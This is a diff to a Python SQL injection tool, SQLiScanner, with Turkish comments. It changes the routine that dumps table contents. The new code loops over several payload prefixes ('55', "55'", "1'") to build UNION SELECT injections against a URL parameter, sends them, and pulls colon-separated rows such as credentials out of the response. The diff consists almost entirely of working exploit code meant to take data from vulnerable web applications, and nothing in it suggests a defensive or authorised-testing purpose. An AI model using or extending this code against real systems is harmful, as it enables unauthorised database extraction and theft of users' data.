@@ -481,27 +481,36 @@ class SQLiScanner:
             db_encoded = database.replace("'", "\\'") 
             table_encoded = table.replace("'", "\\'") 
             
-            payload = f"1' UNION SELECT {payload_str} FROM {db_encoded}.{table_encoded} LIMIT 10--"
-            test_url = self._inject_payload(url, param_name, payload)
-            response = self.session.get(test_url, timeout=self.timeout)
-            
-            # Veri satirlarini bul - ':' ile ayrilmis
-            data_pattern = r'([a-zA-Z0-9_@\.-]+:[a-zA-Z0-9_@\.-]+(?::[a-zA-Z0-9_@\.-]+)?)'
-            matches = re.findall(data_pattern, response.text)
-            
-            seen = set()
-            for match in matches:
-                if match not in seen:
-                    row_data = match.split(':')
-                    if len(row_data) >= 2:
-                        row = {}
-                        for i, col_name in enumerate(cols_to_dump):
-                            if i < len(row_data):
-                                row[col_name] = row_data[i]
-                        data.append(row)
-                        seen.add(match)
-                        if len(data) >= 10:
-                            break
+            # Hem numeric hem string dene
+            for prefix in ["55", "55'", "1'"]:
+                payload = f"{prefix} UNION SELECT {payload_str} FROM {db_encoded}.{table_encoded} LIMIT 10--"
+                test_url = self._inject_payload(url, param_name, payload)
+                response = self.session.get(test_url, timeout=self.timeout)
+                
+                if response.status_code != 200:
+                    continue
+                
+                # Veri satirlarini bul - ':' ile ayrilmis
+                data_pattern = r'([a-zA-Z0-9_@\.-]+:[a-zA-Z0-9_@\.-]+(?::[a-zA-Z0-9_@\.-]+)?)'
+                matches = re.findall(data_pattern, response.text)
+                
+                seen = set()
+                for match in matches:
+                    if match not in seen:
+                        row_data = match.split(':')
+                        if len(row_data) >= 2:
+                            row = {}
+                            for i, col_name in enumerate(cols_to_dump):
+                                if i < len(row_data):
+                                    row[col_name] = row_data[i]
+                            data.append(row)
+                            seen.add(match)
+                            if len(data) >= 10:
+                                break
+                
+                # Eger data bulunduysa dongu'den cik
+                if data:
+                    break
             
             return data
         except Exception as e:
